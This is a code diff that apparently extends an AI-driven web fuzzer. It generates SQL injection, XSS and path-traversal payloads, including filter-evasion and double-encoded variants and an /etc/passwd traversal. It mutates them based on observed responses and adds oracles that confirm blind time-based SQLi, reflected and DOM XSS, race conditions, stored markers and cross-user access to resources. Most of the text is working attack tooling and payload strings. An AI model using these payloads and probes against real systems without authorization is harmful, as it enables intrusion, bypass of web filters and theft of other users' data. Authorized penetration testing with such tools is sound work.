+        if behavior == "error_echo" or "sql_error" in sig_blob or "sqlish" in low_parent or cat in ("sqli", "sql_injection"):
+            add("'%20AND%201=2--", cat, "feedback mutation: boolean false branch", "error/sql signal observed", parent)
+            add("'%20UNION%20SELECT%20NULL--", cat, "feedback mutation: union arity probe", "error/sql signal observed", parent)
+            add("'%20ORDER%20BY%201--", cat, "feedback mutation: column order probe", "error/sql signal observed", parent)
+            add("%2527%2520OR%25201%253D1--", cat, "feedback mutation: double-encoded quote tautology", "error/sql signal observed", parent)
+            add("';SELECT%20sleep(1)--", cat, "feedback mutation: timing oracle confirmation", "error/sql signal observed", parent)
+        if behavior == "rejected":
+            # Filter-evasion mutations from the actual rejection behavior.
+            add("%27%20OR%20%271%27%3D%271", cat, "feedback mutation: filter evasion quote/operator split", "request rejected by filter", parent)
+            add("'%09OR%091=1--", cat, "feedback mutation: tab-separated keywords", "request rejected by filter", parent)
+            add("'/*!50000OR*/1=1--", cat, "feedback mutation: versioned comment keyword", "request rejected by filter", parent)
+            add("%253Csvg%252Fonload%253Dalert(1)%253E", cat, "feedback mutation: double-encoded tag", "request rejected by filter", parent)
+            add("%252e%252e%252f%252e%252e%252fetc%252fpasswd", cat, "feedback mutation: double-encoded traversal", "request rejected by filter", parent)
+        elif behavior == "encoded":
+            add("%2527%2520OR%25201%253D1--", cat, "feedback mutation: double URL-encode breakout chars", "payload transformed/encoded by filter", parent)
+            add("%253Csvg%252Fonload%253Dconfirm(1)%253E", cat, "feedback mutation: double-encoded SVG handler", "payload transformed/encoded by filter", parent)
+            add("'%20%2F%2A%21OR%2A%2F%201%3D1--", cat, "feedback mutation: comment-split operator", "payload transformed/encoded by filter", parent)
+        if fb.get("reflected"):
+            context = str(ctx.get("context") or "html_text")
+            if context in ("attribute_double", "attribute_single"):
+                q = '"' if context == "attribute_double" else "'"
+                add(f"{q}%20autofocus%20onfocus%3Dalert(1)%20x%3D{q}", cat if cat != "generic" else "xss", "feedback mutation: attribute breakout handler", f"reflection in {context}", parent)
+            elif context == "script":
+                add("'%3Balert(1)%2F%2F", cat if cat != "generic" else "xss", "feedback mutation: script-context breakout", "reflection in script context", parent)
+            elif context == "tag_name":
+                add("onload%3Dalert(1)%20src%3Dx", cat if cat != "generic" else "xss", "feedback mutation: tag attribute injection", "reflection inside tag context", parent)
+            else:
+                add("%3Csvg%2Fonload%3Dconfirm(1)%3E", cat if cat != "generic" else "xss", "feedback mutation: html-context svg handler", "reflection in html context", parent)
+        if fb.get("time_based_candidate"):
+            add(re.sub(r"sleep\s*\(\s*\d+\s*\)", "sleep(1)", _decoded(parent), flags=re.I), cat, "feedback mutation: reduced time oracle control", "time-based candidate needs control sample", parent)
+        if behavior == "diff" or not out:
+            add(parent + "%20%2F%2Aprobe%2A%2F", cat, "feedback mutation: inline comment suffix", "differential response without signal", parent)
+            if "%" in parent:
+                add(parent.replace("%", "%25"), cat, "feedback mutation: double-percent re-encoding", "differential response without signal", parent)
+    return out[:count]
+
+
+# ---------------------------------------------------------------------------
+# 4. Stateful session graph
+# ---------------------------------------------------------------------------
+ID_PATTERNS = [
+    re.compile(r'"(?:id|userId|user_id|basketId|basket_id|productId|product_id|orderId|order_id)"\s*:\s*(\d{1,12})', re.I),
+    re.compile(r"/(?:rest|api|v\d)/(?:[A-Za-z0-9_-]+/){1,3}(\d{1,12})(?:[/?#]|$)"),
+]
+URL_RE = re.compile(r"https?://[^\s\"'<>]{4,200}")
+
+
+def _extract_resources(text: str, base_url: str, limit: int = 20) -> List[Dict[str, Any]]:
+    if not text:
+        return []
+    host = urlparse(base_url).netloc
+    found: List[Dict[str, Any]] = []
+    seen: set = set()
+    for m in URL_RE.finditer(text):
+        url = m.group(0).rstrip(").,;")
+        parsed = urlparse(url)
+        if parsed.netloc and parsed.netloc == host:
+            key = ("url", url)
+            if key not in seen:
+                seen.add(key)
+                found.append({"kind": "url", "value": url[:240]})
+    for rx in ID_PATTERNS:
+        for m in rx.finditer(text):
+            val = m.group(1)
+            key = ("id", val)
+            if key not in seen:
+                seen.add(key)
+                found.append({"kind": "id", "value": val})
+    return found[:limit]
+
+
+def build_state_graph(
+    target_url: str,
+    keyword: str,
+    identities: Sequence[Dict[str, Any]],
+    baseline: Dict[str, Any],
+    enriched_hits: Iterable[Dict[str, Any]],
+    findings: Sequence[Dict[str, Any]],
+    authz_report: Optional[Dict[str, Any]] = None,
+    feedback: Optional[List[Dict[str, Any]]] = None,
+    round_reports: Optional[List[Dict[str, Any]]] = None,
+) -> Dict[str, Any]:
+    nodes: Dict[str, Dict[str, Any]] = {}
+    edges: List[Dict[str, Any]] = []
+    resources: List[Dict[str, Any]] = []
+    sequences: List[Dict[str, Any]] = []
+    res_seen: set = set()
+
+    def add_node(nid: str, kind: str, label: str, **meta: Any) -> str:
+        if nid not in nodes:
+            nodes[nid] = {"id": nid, "type": kind, "label": label[:240], **meta}
+        return nid
+
+    def add_edge(src: str, dst: str, etype: str, label: str = "", **meta: Any) -> None:
+        edge = {"from": src, "to": dst, "type": etype, "label": label[:240], **meta}
+        if edge not in edges:
+            edges.append(edge)
+
+    ep_node = add_node("endpoint:target", "endpoint", target_url, keyword=keyword, method="request")
+    add_node("param:" + keyword, "parameter", keyword)
+    add_edge("param:" + keyword, ep_node, "injects_into")
+    for ident in identities or []:
+        name = str(ident.get("name") or "identity")
+        add_node(f"identity:{name}", "identity", str(ident.get("username") or name), authenticated=bool(ident.get("authenticated")), auth_mode=ident.get("auth_mode"))
+        add_edge(f"identity:{name}", ep_node, "can_request")
+    add_node("response:baseline", "response", f"HTTP {baseline.get('status')} {baseline.get('length')}B", status=baseline.get("status"), length=baseline.get("length"))
+    add_edge(ep_node, "response:baseline", "baseline_response")
+
+    for idx, hit in enumerate(list(enriched_hits or [])[:80]):
+        if hit.get("baseline_like") and not hit.get("signals"):
+            continue
+        payload = str(hit.get("payload") or "")[:120]
+        hnode = add_node(
+            f"response:hit:{idx}",
+            "response",
+            f"HTTP {hit.get('status')} {hit.get('length')}B",
+            payload=payload,
+            status=hit.get("status"),
+            length=hit.get("length"),
+            signals=(hit.get("signals") or [])[:4],
+        )
+        add_edge(ep_node, hnode, "fuzzed_with", payload=payload)
+        for res in _extract_resources(str(hit.get("body_snippet") or ""), target_url):
+            rid = f"resource:{res['kind']}:{res['value']}"
+            if rid not in res_seen:
+                res_seen.add(rid)
+                add_node(rid, "resource", str(res["value"]), resource_kind=res["kind"])
+                resources.append(res)
+            add_edge(hnode, rid, "reveals_resource")
+
+    for idx, fb in enumerate(feedback or []):
+        if not fb.get("payload"):
+            continue
+        fnode = add_node(
+            f"feedback:{idx}",
+            "observation",
+            str(fb.get("filter_behavior") or "diff"),
+            payload=str(fb.get("payload"))[:120],
+            behavior=fb.get("filter_behavior"),
+            signals=(fb.get("signals") or [])[:3],
+        )
+        add_edge(ep_node, fnode, "observed_feedback")
+        for res in _extract_resources(str(fb.get("body_snippet") or ""), target_url):
+            rid = f"resource:{res['kind']}:{res['value']}"
+            if rid not in res_seen:
+                res_seen.add(rid)
+                add_node(rid, "resource", str(res["value"]), resource_kind=res["kind"])
+                resources.append(res)
+            add_edge(fnode, rid, "reveals_resource")
+
+    for idx, f in enumerate(findings or []):
+        fn = add_node(f"finding:{idx}", "finding", str(f.get("title") or "")[:120], category=f.get("category"), severity=f.get("severity"))
+        add_edge(ep_node, fn, "confirmed_finding", payload=str(f.get("payload") or "")[:120])
+
+    # Authz fixed-URL sequences: primary resource -> secondary/anonymous probe.
+    if isinstance(authz_report, dict):
+        for ci, chk in enumerate(authz_report.get("fixed_url_checks") or []):
+            url = str(chk.get("url") or "")
+            p = chk.get("primary") or {}
+            s = chk.get("secondary") or {}
+            a = chk.get("anonymous") or {}
+            rnode = add_node(f"resource:url:{url}", "resource", url, resource_kind="fixed_url")
+            if {"kind": "url", "value": url} not in resources and url:
+                resources.append({"kind": "url", "value": url})
+            add_node("identity:primary", "identity", "primary")
+            add_edge("identity:primary", rnode, "probe", status=p.get("status"), denied=p.get("denied"))
+            if authz_report.get("identities"):
+                for ident in authz_report.get("identities") or []:
+                    name = str(ident.get("name") or "")
+                    if name and f"identity:{name}" not in nodes:
+                        add_node(f"identity:{name}", "identity", str(ident.get("username") or name))
+            outcome = "cross-user-accessible" if (s and not s.get("denied") and float(s.get("similarity_to_primary") or 0) >= 0.9) else "denied-or-different"
+            if s:
+                sec_id = "identity:secondary"
+                if sec_id not in nodes:
+                    add_node(sec_id, "identity", "secondary")
+                add_edge(sec_id, rnode, "probe", status=s.get("status"), denied=s.get("denied"), similarity=s.get("similarity_to_primary"))
+            if a:
+                anon_id = "identity:anonymous" if "identity:anonymous" in nodes else add_node("identity:anonymous", "identity", "anonymous")
+                add_edge(anon_id, rnode, "probe", status=a.get("status"), denied=a.get("denied"), similarity=a.get("similarity_to_primary"))
+            sequences.append(
+                {
+                    "id": f"authz_fixed_{ci + 1}",
+                    "kind": "create_or_use_resource_switch_identity_probe",
+                    "resource": url,
+                    "steps": [
+                        {"actor": "primary", "action": "GET", "status": p.get("status"), "denied": p.get("denied")},
+                        {"actor": "secondary", "action": "GET", "status": s.get("status") if s else None, "denied": s.get("denied") if s else None},
+                        {"actor": "anonymous", "action": "GET", "status": a.get("status"), "denied": a.get("denied")},
+                    ],
+                    "outcome": outcome,
+                }
+            )
+
+    # Round-to-round feedback mutation chain as executable state sequence.
+    rounds = sorted(list(round_reports or []), key=lambda r: r.get("round", 0))
+    for i in range(1, len(rounds)):
+        prev, cur = rounds[i - 1], rounds[i]
+        derived = cur.get("derived_from_analysis_round")
+        if not derived:
+            continue
+        seq = {
+            "id": f"adaptive_round_{cur.get('round')}",
+            "kind": "observe_feedback_mutate_reexecute",
+            "source_round": prev.get("round"),
+            "target_round": cur.get("round"),
+            "steps": [
+                {"step": "observe", "anomalies": prev.get("anomalous_responses"), "signals": len(prev.get("signals") or [])},
+                {"step": "analyze", "analysis_round": derived},
+                {"step": "mutate", "payloads": cur.get("feedback_mutations") or 0, "derived_from": derived},
+                {"step": "reexecute", "payloads_tested": cur.get("payloads_tested")},
+            ],
+            "outcome": "linked" if cur.get("payloads_tested") else "empty",
+        }
+        sequences.append(seq)
+
+    # Pattern summary helper for brain/prompt use.
+    summary = {
+        "nodes": len(nodes),
+        "edges": len(edges),
+        "endpoints": sum(1 for n in nodes.values() if n.get("type") == "endpoint"),
+        "identities": sum(1 for n in nodes.values() if n.get("type") == "identity"),
+        "responses": sum(1 for n in nodes.values() if n.get("type") == "response"),
+        "observations": sum(1 for n in nodes.values() if n.get("type") == "observation"),
+        "resources": len(resources),
+        "findings": sum(1 for n in nodes.values() if n.get("type") == "finding"),
+        "sequences": len(sequences),
+        "sequences_executed": sum(1 for s in sequences if s.get("outcome") in ("linked", "cross-user-accessible", "denied-or-different")),
+        "resource_values": [str(r.get("value"))[:120] for r in resources[:10]],
+    }
+    return {
+        "nodes": list(nodes.values()),
+        "edges": edges,
+        "resources": resources,
+        "sequences": sequences,
+        "summary": summary,
+    }
+
+
+def save_state_graph(path: str, graph: Dict[str, Any]) -> None:
+    with open(path, "w", encoding="utf-8") as fh:
+        json.dump(graph, fh, ensure_ascii=False, indent=2)
+
+
+# ---------------------------------------------------------------------------
+# 5. Verification oracles beyond SSRF
+# ---------------------------------------------------------------------------
+def timing_oracle(
+    probe_fn: Callable[[str], Dict[str, Any]],
+    payload: str,
+    baseline_payload: str = "__ffufai_oracle_baseline__",
+    samples: int = 3,
+    min_delta: float = 1.2,
+    min_margin: float = 0.25,
+) -> Dict[str, Any]:
+    """Statistical multi-sample timing oracle for blind/time-based SQLi.
+
+    Confirms only when every payload sample is slower than every baseline
+    sample by a margin and the median delta exceeds `min_delta` seconds.
+    """
+    samples = max(2, min(5, int(samples)))
+    base_times: List[float] = []
+    pay_times: List[float] = []
+    pay_meta: List[Dict[str, Any]] = []
+    for _ in range(samples):
+        t0 = time.perf_counter()
+        res = probe_fn(baseline_payload)
+        base_times.append(time.perf_counter() - t0)
+        if res.get("error"):
+            # Keep timing but note fetch error.
+            pass
+    for _ in range(samples):
+        t0 = time.perf_counter()
+        res = probe_fn(payload)
+        pay_times.append(time.perf_counter() - t0)
+        pay_meta.append({"status": res.get("status"), "length": res.get("length"), "error": res.get("error", "")})
+    base_med = statistics.median(base_times)
+    pay_med = statistics.median(pay_times)
+    delta = pay_med - base_med
+    errors = all(bool(m.get("error")) for m in pay_meta)
+    confirmed = bool(
+        not errors
+        and delta >= float(min_delta)
+        and min(pay_times) > max(base_times) + float(min_margin)
+    )
+    return {
+        "type": "timing_blind_sqli",
+        "payload": payload[:200],
+        "confirmed": confirmed,
+        "baseline_times": [round(t, 3) for t in base_times],
+        "payload_times": [round(t, 3) for t in pay_times],
+        "baseline_median_s": round(base_med, 3),
+        "payload_median_s": round(pay_med, 3),
+        "delta_median_s": round(delta, 3),
+        "threshold_s": float(min_delta),
+        "samples": samples,
+        "statuses": [m.get("status") for m in pay_meta],
+        "evidence": (
+            f"median baseline {base_med:.2f}s vs payload {pay_med:.2f}s "
+            f"(delta {delta:.2f}s over {samples} samples)"
+        ),
+    }
+
+
+class _XSSParser(HTMLParser):
+    def __init__(self, marker: str):
+        super().__init__(convert_charrefs=False)
+        self.marker = marker.lower()
+        self.hits: List[str] = []
+        self.in_script = False
+        self.script_buf = ""
+
+    def handle_starttag(self, tag: str, attrs: List[Tuple[str, Optional[str]]]) -> None:
+        low = tag.lower()
+        if low == "script":
+            self.in_script = True
+            self.script_buf = ""
+        for name, value in attrs:
+            n = (name or "").lower()
+            v = (value or "").lower()
+            if n.startswith("on") and (self.marker in v or not self.marker):
+                self.hits.append(f"<{low} {n}=...>")
+            if low in ("svg", "iframe", "object", "embed", "img", "body") and n in ("src", "data", "href") and ("javascript:" in v or self.marker in v):
+                self.hits.append(f"<{low} {n}=...>")
+        if self.marker and self.marker in (self.get_starttag_text() or "").lower() and any((n or "").lower().startswith("on") for n, _ in attrs):
+            self.hits.append(f"<{low} ...{self.marker[:40]}>")
+
+    def handle_data(self, data: str) -> None:
+        if self.in_script:
+            self.script_buf += data
+            if self.marker and self.marker in self.script_buf.lower():
+                self.hits.append("<script>...</script>")
+
+    def handle_endtag(self, tag: str) -> None:
+        if tag.lower() == "script":
+            self.in_script = False
+
+
+def dom_xss_oracle(payload: str, body: str) -> Dict[str, Any]:
+    """Static DOM/HTML-context verification for unescaped XSS reflections."""
+    dec = _decoded(payload)
+    low_body = (body or "").lower()
+    marker = dec.lower()[:60]
+    parser = _XSSParser(marker)
+    try:
+        parser.feed(body or "")
+        parser.close()
+    except Exception:
+        pass
+    raw_present = bool(marker) and marker in low_body and not any(
+        enc in low_body for enc in (marker.replace("<", "&lt;"), marker.replace("<", "\\u003c"))
+    )
+    confirmed = bool(parser.hits and raw_present)
+    return {
+        "type": "xss_dom_static",
+        "payload": payload[:200],
+        "confirmed": confirmed,
+        "evidence": (
+            "unescaped active HTML context: " + ", ".join(parser.hits[:3])
+            if confirmed
+            else "no active handler/script context with raw payload found"
+        ),
+        "contexts": parser.hits[:5],
+    }
+
+
+def browser_xss_oracle(url: str, marker: str, timeout_s: float = 8.0) -> Dict[str, Any]:
+    """Optional headless-browser execution oracle (Playwright if installed).
+
+    Returns status=unavailable when Playwright/Chromium is not present, and
+    status=skipped when URL/marker are missing. A dialog/execution marker is
+    required for confirmation.
+    """
+    if not url or not marker:
+        return {"type": "xss_browser", "status": "skipped", "confirmed": False, "evidence": "missing url/marker"}
+    try:
+        from playwright.sync_api import sync_playwright  # type: ignore
+    except Exception:
+        return {"type": "xss_browser", "status": "unavailable", "confirmed": False, "evidence": "playwright not installed"}
+    triggered: Dict[str, Any] = {"hit": False, "detail": ""}
+    try:
+        with sync_playwright() as p:
+            browser = p.chromium.launch(headless=True)
+            page = browser.new_page()
+            page.on("dialog", lambda d: (triggered.update({"hit": True, "detail": d.message or marker}), d.dismiss()))
+            page.goto(url, timeout=int(timeout_s * 1000), wait_until="domcontentloaded")
+            page.wait_for_timeout(1200)
+            content = page.content()
+            browser.close()
+        confirmed = bool(triggered["hit"] or (marker and marker in content))
+        return {
+            "type": "xss_browser",
+            "status": "completed",
+            "url": url[:240],
+            "confirmed": confirmed,
+            "evidence": "browser execution/dialog triggered" if triggered["hit"] else ("marker present in DOM" if confirmed else "no script execution observed"),
+        }
+    except Exception as exc:
+        return {"type": "xss_browser", "status": "failed", "confirmed": False, "evidence": str(exc)[:160]}
+
+
+def race_oracle(
+    probe_fn: Callable[[str], Dict[str, Any]],
+    payload: str,
+    concurrency: int = 5,
+) -> Dict[str, Any]:
+    """Concurrent state oracle: detects inconsistent state under concurrency.
+
+    Sends the same payload concurrently and compares response bodies. It is
+    read-only unless the user explicitly supplies a state-changing request.
+    Confirmation requires >=2 distinct non-error response states.
+    """
+    concurrency = max(2, min(12, int(concurrency)))
+
+    def one(_: int) -> Dict[str, Any]:
+        t0 = time.perf_counter()
+        res = probe_fn(payload)
+        return {
+            "status": res.get("status"),
+            "length": res.get("length"),
+            "body": str(res.get("body") or ""),
+            "error": res.get("error", ""),
+            "seconds": round(time.perf_counter() - t0, 3),
+        }
+
+    with ThreadPoolExecutor(max_workers=concurrency) as pool:
+        results = list(pool.map(one, range(concurrency)))
+    states = set()
+    for r in results:
+        if r.get("error"):
+            continue
+        sig = (r.get("status"), r.get("length"), hashlib.sha256(r.get("body", "").encode("utf-8", "replace")).hexdigest()[:12])
+        states.add(sig)
+    confirmed = len(states) >= 2
+    return {
+        "type": "race_concurrent_state",
+        "payload": payload[:200],
+        "concurrency": concurrency,
+        "confirmed": confirmed,
+        "distinct_states": len(states),
+        "statuses": [r.get("status") for r in results],
+        "seconds": [r.get("seconds") for r in results],
+        "evidence": f"{len(states)} distinct response state(s) across {concurrency} concurrent requests",
+    }
+
+
+def second_order_oracle(
+    probe_fns: Sequence[Callable[[], Dict[str, Any]]],
+    marker: str,
+    delay_s: float = 0.0,
+) -> Dict[str, Any]:
+    """Delayed observation oracle: re-fetch follow-up endpoints for a stored marker."""
+    if delay_s > 0:
+        time.sleep(min(30.0, float(delay_s)))
+    marker = str(marker or "")
+    checks: List[Dict[str, Any]] = []
+    confirmed = False
+    for idx, fn in enumerate(list(probe_fns or [])[:8]):
+        try:
+            res = fn()
+        except Exception as exc:
+            checks.append({"index": idx, "confirmed": False, "error": str(exc)[:120]})
+            continue
+        body = str(res.get("body") or "")
+        hit = bool(marker and marker in body)
+        if hit:
+            confirmed = True
+        checks.append(
+            {
+                "index": idx,
+                "confirmed": hit,
+                "status": res.get("status"),
+                "length": res.get("length"),
+                "matched_marker": hit,
+            }
+        )
+    return {
+        "type": "second_order_stored_observation",
+        "marker": marker[:80],
+        "delay_s": delay_s,
+        "confirmed": confirmed,
+        "checks": checks,
+        "evidence": (
+            "stored marker observed on delayed follow-up"
+            if confirmed
+            else "marker not observed on follow-up endpoints"
+        ),
+    }
